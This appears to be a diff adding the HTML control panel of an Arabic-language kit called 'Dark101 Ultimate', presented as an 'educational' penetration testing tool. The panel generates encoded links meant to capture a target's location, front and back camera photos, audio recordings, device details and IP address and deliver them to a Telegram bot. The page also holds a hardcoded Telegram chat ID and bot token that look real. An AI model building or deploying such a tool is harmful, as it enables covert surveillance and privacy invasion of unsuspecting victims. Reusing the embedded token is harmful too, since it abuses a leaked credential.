@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>Dark101 Ultimate - لوحة التحكم</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{background:#0a0f1a;font-family:Tahoma,sans-serif;padding:20px}
+        .box{max-width:550px;margin:0 auto;background:#141a2a;border-radius:20px;padding:25px}
+        h1{color:#00d4ff;text-align:center}
+        .sub{color:#8892b0;text-align:center;margin:10px 0}
+        .warning{background:#ff444420;border:1px solid #ff4444;border-radius:12px;padding:12px;margin-bottom:20px;color:#ff8888;font-size:12px;text-align:center}
+        label{display:block;color:#ccd6f6;margin:15px 0 8px}
+        input{width:100%;padding:12px;border-radius:12px;border:1px solid #00d4ff;background:#0a0f1a;color:#fff}
+        .checkbox-group{background:#00d4ff10;border-radius:15px;padding:15px;margin:20px 0}
+        .checkbox-item{display:flex;align-items:center;gap:12px;padding:8px 0}
+        .btn{width:100%;padding:14px;background:#00d4ff;border:none;border-radius:40px;color:#000;font-weight:bold;cursor:pointer;margin-top:15px}
+        .result{margin-top:20px;background:#00d4ff20;border-radius:12px;padding:12px;display:none;gap:10px}
+        .copy-btn{background:#0077ff;border:none;padding:8px 18px;border-radius:25px;color:#fff;cursor:pointer}
+        footer{text-align:center;margin-top:25px;color:#5a6e8a;font-size:11px}
+        hr{margin:15px 0}
+    </style>
+</head>
+<body>
+<div class="box">
+    <h1>🛡️ Dark101 Ultimate</h1>
+    <div class="sub">أداة اختبار اختراق أخلاقي</div>
+    <div class="warning">⚠️ للأغراض التعليمية فقط - اختبر على نفسك</div>
+    
+    <label>📱 الـ Chat ID الخاص بك</label>
+    <input type="text" id="masterChat" value="5849068535">
+    
+    <label>🤖 توكن البوت الخاص بك</label>
+    <input type="text" id="masterToken" value="8425168324:AAGiTTzty3oL5GMUtMWa74ejRKm7DJlTayU">
+    
+    <hr>
+    
+    <label>🎯 Chat ID المستهدف</label>
+    <input type="text" id="targetChat" placeholder="أدخل Chat ID المستهدف">
+    
+    <label>🤖 توكن البوت المستهدف</label>
+    <input type="text" id="targetToken" placeholder="أدخل توكن المستهدف">
+    
+    <hr>
+    
+    <div class="checkbox-group">
+        <div class="checkbox-item"><input type="checkbox" id="loc" checked><label>📍 الموقع الجغرافي</label></div>
+        <div class="checkbox-item"><input type="checkbox" id="front" checked><label>📸 صورة كاميرا أمامية</label></div>
+        <div class="checkbox-item"><input type="checkbox" id="back"><label>📷 صورة كاميرا خلفية</label></div>
+        <div class="checkbox-item"><input type="checkbox" id="audio"><label>🎤 تسجيل صوتي</label></div>
+        <div class="checkbox-item"><input type="checkbox" id="deviceInfo" checked><label>📱 معلومات الجهاز</label></div>
+        <div class="checkbox-item"><input type="checkbox" id="ip" checked><label>🌐 كشف IP</label></div>
+    </div>
+    
+    <button class="btn" id="generateBtn">🚀 إنشاء رابط</button>
+    
+    <div id="result" class="result">
+        <div id="linkText" style="flex:1;font-size:12px"></div>
+        <button class="copy-btn" id="copyBtn">نسخ</button>
+    </div>
+    <footer>Dark101 Ultimate</footer>
+</div>
+
+<script>
+document.getElementById('generateBtn').onclick = function() {
+    const mc = document.getElementById('masterChat').value;
+    const mt = document.getElementById('masterToken').value;
+    const tc = document.getElementById('targetChat').value;
+    const tt = document.getElementById('targetToken').value;
+    if(!mc || !mt || !tc || !tt) return alert('املأ جميع الحقول');
+    
+    const f = [];
+    if(document.getElementById('loc').checked) f.push('loc');
+    if(document.getElementById('front').checked) f.push('front');
+    if(document.getElementById('back').checked) f.push('back');
+    if(document.getElementById('audio').checked) f.push('audio');
+    if(document.getElementById('deviceInfo').checked) f.push('info');
+    if(document.getElementById('ip').checked) f.push('ip');
+    
+    const data = {mc,mt,tc,tt,f:f.join(',')};
+    const link = window.location.href.split('?')[0] + '?d=' + btoa(JSON.stringify(data));
+    document.getElementById('linkText').innerText = link;
+    document.getElementById('result').style.display = 'flex';
+};
+
+document.getElementById('copyBtn').onclick = function() {
+    navigator.clipboard.writeText(document.getElementById('linkText').innerText);
+    alert('تم النسخ');
+};
+</script>
+</body>
+</html>
